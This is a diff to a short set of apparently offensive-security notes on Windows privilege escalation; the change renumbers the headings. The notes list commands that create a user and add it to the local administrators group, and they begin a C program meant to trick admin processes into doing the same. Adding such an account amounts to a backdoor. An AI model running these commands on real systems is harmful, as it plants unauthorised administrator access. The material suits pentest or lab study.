@@ -1,14 +1,14 @@
 ## Notes
 * Already had admin privilege
 
-## Check if has admin privilege
+## 1. Check if has admin privilege
 * mkdir C:\test
 
-## If having a SYSTEM SHELL
+## 2A. If having a SYSTEM SHELL
 * net user newuser newpass /add
 * net localgroup administrators newuser /add
 
-## If has no SYSTEM Shell, to leverage the admin processes to run these exe files.
+## 2B. If has no SYSTEM Shell, to trick the admin processes to add admin user
 ### Add newuser with newpass
 vim addnewuser.c
 * `#include <stdlib.h> /* system, NULL, EXIT_FAILURE */`
